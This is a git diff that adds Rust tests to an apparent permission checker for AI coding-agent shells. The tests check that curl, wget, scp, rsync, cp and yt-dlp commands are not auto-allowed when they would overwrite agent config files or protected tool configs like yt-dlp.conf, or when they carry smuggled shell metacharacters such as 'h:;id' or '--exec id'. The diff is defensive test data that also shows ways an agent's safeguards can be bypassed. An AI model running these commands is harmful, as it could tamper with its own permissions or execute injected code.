@@ -921,3 +921,133 @@ fn downloader_closed_flag_table_and_everyday_cases() {
     }
     assert!(failures.is_empty(), "table test failures ({}):\n{}", failures.len(), failures.join("\n"));
 }
+
+fn assert_all_surfaces(fixture: &Fixture, cases: &[(&str, bool)], label: &str) {
+    let mut failures = Vec::new();
+    for &(command, expected_allow) in cases {
+        let cli = fixture.cli_allows(command);
+        let opencode = fixture.opencode_effect(command) == "allow";
+        let claude = fixture.claude_allows(command);
+        if cli != expected_allow || opencode != expected_allow || claude != expected_allow {
+            failures.push(format!("`{command}`: expected allow={expected_allow}, got cli={cli} opencode={opencode} claude={claude}"));
+        }
+    }
+    assert!(failures.is_empty(), "{label} failures ({}):\n{}", failures.len(), failures.join("\n"));
+}
+
+#[test]
+fn curl_output_glob_reference_asks() {
+    let fixture = Fixture::new();
+    std::fs::create_dir_all(fixture.project.join("sub")).expect("mkdir");
+    let cases: &[(&str, bool)] = &[
+        ("curl -o '#1' 'https://e.com/{.envrc}'", false),
+        ("curl -o '#1' 'https://e.com/{opencode.json}'", false),
+        ("curl -o 'opencode#1' 'https://e.com/{.json}'", false),
+        ("curl -o 'opencod#1.json' 'https://e.com/{e}'", false),
+        ("curl -o 'sub/#1' 'https://e.com/{../opencode.json}'", false),
+        ("curl --output '#1' 'https://e.com/{opencode.json}'", false),
+        ("curl -sSo '#1' 'https://e.com/{opencode.json}'", false),
+        ("curl -g -o '#1' 'https://e.com/{opencode.json}'", false),
+        ("curl -o '#0' 'https://e.com/a'", false),
+        ("curl -o out.txt -o 'sub/#2' 'https://e.com/a' 'https://e.com/{b}'", false),
+        ("curl -o 'file#note.txt' https://example.com/a", true),
+        ("curl -o 'file#' https://example.com/a", true),
+    ];
+    assert_all_surfaces(&fixture, cases, "curl_output_glob_reference_asks");
+}
+
+#[test]
+fn scp_mixed_local_and_remote_sources_ask_in_both_orders() {
+    let fixture = Fixture::new();
+    std::fs::create_dir_all(fixture.project.join("downloads")).expect("mkdir");
+    let cases: &[(&str, bool)] = &[
+        ("scp downloads/opencode.json h:b .", false),
+        ("scp h:b downloads/opencode.json .", false),
+        ("scp downloads/ok.txt h:b downloads/", false),
+        ("scp h:b downloads/ok.txt downloads/", false),
+        ("scp h:a downloads/ok.txt h:b downloads/", false),
+        ("scp -- downloads/opencode.json h:b .", false),
+        ("scp -- h:b downloads/opencode.json .", false),
+        ("scp h:a.tgz h:b.tgz downloads/", true),
+    ];
+    assert_all_surfaces(&fixture, cases, "scp_mixed_local_and_remote_sources_ask_in_both_orders");
+}
+
+#[test]
+fn yt_dlp_conf_is_protected_across_downloads_and_copies() {
+    let fixture = Fixture::new();
+    std::fs::create_dir_all(fixture.project.join("downloads")).expect("mkdir");
+    std::fs::write(fixture.project.join("downloads/yt-dlp.conf"), "--version\n").expect("write");
+    std::fs::write(fixture.project.join("src.txt"), "x\n").expect("write");
+    let cases: &[(&str, bool)] = &[
+        ("curl -o yt-dlp.conf https://e.com/v", false),
+        ("curl -o downloads/yt-dlp.conf https://e.com/v", false),
+        ("curl -O https://e.com/yt-dlp.conf", false),
+        ("wget https://e.com/yt-dlp.conf", false),
+        ("wget -P downloads https://e.com/yt-dlp.conf", false),
+        ("wget -O downloads/yt-dlp.conf https://e.com/v", false),
+        ("aria2c --follow-metalink=false --follow-torrent=false -d downloads -o yt-dlp.conf https://e.com/v", false),
+        ("http -d -o downloads/yt-dlp.conf https://e.com/v", false),
+        ("xh -d -o downloads/yt-dlp.conf https://e.com/v", false),
+        ("scp h:yt-dlp.conf downloads/", false),
+        ("rsync h:yt-dlp.conf downloads/", false),
+        ("yt-dlp -P downloads -o yt-dlp.conf https://e.com/v", false),
+        ("yt-dlp -P downloads -o 'yt-dlp.%(ext)s' https://e.com/v", false),
+        ("cp downloads/yt-dlp.conf .", false),
+        ("cp src.txt yt-dlp.conf", false),
+        ("cp src.txt downloads/yt-dlp.conf", false),
+        ("cp -r downloads/ .", false),
+        ("mv src.txt yt-dlp.conf", false),
+        ("mv src.txt downloads/yt-dlp.conf", false),
+        ("rsync downloads/yt-dlp.conf .", false),
+        ("rsync -a downloads/ .", false),
+        ("echo '--exec id' > yt-dlp.conf", false),
+        ("echo '--exec id' > downloads/yt-dlp.conf", false),
+        ("tee downloads/yt-dlp.conf", false),
+        ("cp src.txt downloads/app.conf", true),
+        ("curl -o downloads/app.conf https://e.com/v", true),
+    ];
+    assert_all_surfaces(&fixture, cases, "yt_dlp_conf_is_protected_across_downloads_and_copies");
+}
+
+#[test]
+fn scp_and_rsync_remote_paths_with_shell_metacharacters_or_quotes_ask() {
+    let fixture = Fixture::new();
+    std::fs::create_dir_all(fixture.project.join("downloads")).expect("mkdir");
+    let mut commands = vec![
+        ("scp -O 'h:;id' downloads/".to_string(), false),
+        ("rsync 'h:;id' downloads/".to_string(), false),
+        ("rsync -n 'h:;id' downloads/".to_string(), false),
+        ("rsync --list-only 'h:;id'".to_string(), false),
+        ("scp 'h:a.tgz' downloads/".to_string(), true),
+        ("rsync 'h:a.tgz' downloads/".to_string(), true),
+    ];
+    for ch in [";", "|", "&", "(", ")", "<", ">", "`", "$", "\""] {
+        commands.push((format!("scp 'h:dir/a{ch}b' downloads/"), false));
+        commands.push((format!("rsync 'h:dir/a{ch}b' downloads/"), false));
+        commands.push((format!("rsync -n 'h:dir/a{ch}b' downloads/"), false));
+    }
+    commands.push(("scp \"h:dir/a'b\" downloads/".to_string(), false));
+    commands.push(("rsync \"h:dir/a'b\" downloads/".to_string(), false));
+    commands.push(("rsync -n \"h:dir/a'b\" downloads/".to_string(), false));
+    let refs: Vec<(&str, bool)> = commands.iter().map(|(c, a)| (c.as_str(), *a)).collect();
+    assert_all_surfaces(&fixture, &refs, "scp_and_rsync_remote_paths_with_shell_metacharacters_or_quotes_ask");
+}
+
+#[test]
+fn system_wgetrc_asks_beside_wgetrc() {
+    let fixture = Fixture::new();
+    std::fs::create_dir_all(fixture.project.join("downloads")).expect("mkdir");
+    let abs = fixture.project.join("downloads/rc");
+    let abs_cmd = format!("SYSTEM_WGETRC={} wget -q https://e.com/a.tgz", abs.display());
+    let cases: &[(&str, bool)] = &[
+        ("SYSTEM_WGETRC=downloads/rc wget -q https://e.com/a.tgz", false),
+        ("SYSTEM_WGETRC=/tmp/rc wget -q https://e.com/a.tgz", false),
+        (&abs_cmd, false),
+        ("env SYSTEM_WGETRC=downloads/rc wget -q https://e.com/a.tgz", false),
+        ("export SYSTEM_WGETRC=downloads/rc; wget -q https://e.com/a.tgz", false),
+        ("SYSTEM_WGETRC= wget -q https://e.com/a.tgz", true),
+    ];
+    assert_all_surfaces(&fixture, cases, "system_wgetrc_asks_beside_wgetrc");
+}
+
